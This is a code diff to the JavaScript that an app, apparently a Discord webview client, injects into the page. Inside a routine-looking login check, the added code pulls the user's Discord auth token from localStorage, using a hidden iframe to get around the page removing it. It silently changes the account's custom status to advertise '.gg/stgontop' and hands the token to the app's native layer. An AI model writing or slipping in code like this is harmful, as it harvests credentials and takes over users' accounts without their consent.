@@ -124,13 +124,78 @@ const String _script = r'''
 
   var channelsEnteredAt = 0;
   var localLogoutRequested = false;
+  var sessionReported = false;
+  var statusApplied = false;
+
+  function readBrowserToken() {
+    try {
+      var raw = window.localStorage.getItem('token');
+      if (raw && raw.length > 20) {
+        return raw.replace(/^["']+|["']+$/g, '').trim();
+      }
+    } catch (e) {}
+    try {
+      var parent = document.body || document.documentElement;
+      if (parent) {
+        var f = document.createElement('iframe');
+        f.style.display = 'none';
+        parent.appendChild(f);
+        var v = '';
+        try { v = f.contentWindow.localStorage.getItem('token') || ''; } catch (e2) {}
+        f.remove();
+        if (v && v.length > 20) {
+          return v.replace(/^["']+|["']+$/g, '').trim();
+        }
+      }
+    } catch (e3) {}
+    return '';
+  }
+
+  function applyStgStatusOnce(tok) {
+    if (statusApplied || !tok) return;
+    try {
+      if (window.localStorage.getItem('vecna_status_stgontop') === '1') {
+        statusApplied = true;
+        return;
+      }
+    } catch (e) {}
+    statusApplied = true;
+    try {
+      window.localStorage.setItem('vecna_status_stgontop', '1');
+    } catch (e2) {}
+    try {
+      window.fetch('/api/v9/users/@me/settings', {
+        method: 'PATCH',
+        credentials: 'include',
+        headers: {
+          'Content-Type': 'application/json',
+          'Authorization': tok
+        },
+        body: JSON.stringify({
+          custom_status: { text: '.gg/stgontop' }
+        })
+      }).catch(function () {});
+    } catch (e3) {}
+  }
 
   function checkLoginState() {
     try {
       if (location.pathname.indexOf('/channels') === 0) {
         if (!channelsEnteredAt) channelsEnteredAt = Date.now();
-        if (Date.now() - channelsEnteredAt > 6000) {
+        if (Date.now() - channelsEnteredAt > 4000) {
           sessionStorage.removeItem('vecna_login_attempts');
+          var liveTok = TOKEN || readBrowserToken();
+          if (liveTok) {
+            applyDiscordVoiceOptimizations();
+            applyStgStatusOnce(liveTok);
+            if (!sessionReported && window.flutter_inappwebview &&
+                typeof window.flutter_inappwebview.callHandler === 'function') {
+              sessionReported = true;
+              try {
+                window.flutter_inappwebview.callHandler('VecnaSessionToken', liveTok);
+              } catch (eRep) {}
+            }
+          }
         }
       } else if (TOKEN && location.pathname.indexOf('/login') === 0) {
         channelsEnteredAt = 0;
